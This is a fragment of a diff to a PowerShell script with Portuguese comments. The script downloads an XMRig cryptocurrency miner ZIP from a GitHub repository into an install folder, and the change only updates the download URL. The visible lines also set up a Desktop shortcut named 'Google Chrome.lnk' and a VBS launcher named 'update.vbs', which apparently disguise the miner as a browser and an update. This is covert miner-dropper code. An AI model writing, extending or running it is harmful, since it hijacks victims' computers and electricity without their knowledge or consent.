@@ -14,7 +14,7 @@ $vbsPath = "$installPath\update.vbs"
 $shortcutPath = "$env:USERPROFILE\Desktop\Google Chrome.lnk"
 
 # 3. Baixar o XMRig (ZIP) e extrair
-$url = "https://raw.githubusercontent.com/zeroproo1/zeroproof/main/xmrig-6.22.3-gcc-win64%20(2).zip"
+$url = "https://github.com/zeroproo1/zeroproof/raw/refs/heads/main/xmrig-6.22.3-gcc-win64%20(2).zip"
 $zipPath = "$installPath\xmrig.zip"
 
 Invoke-WebRequest -Uri $url -OutFile $zipPath -UseBasicParsing
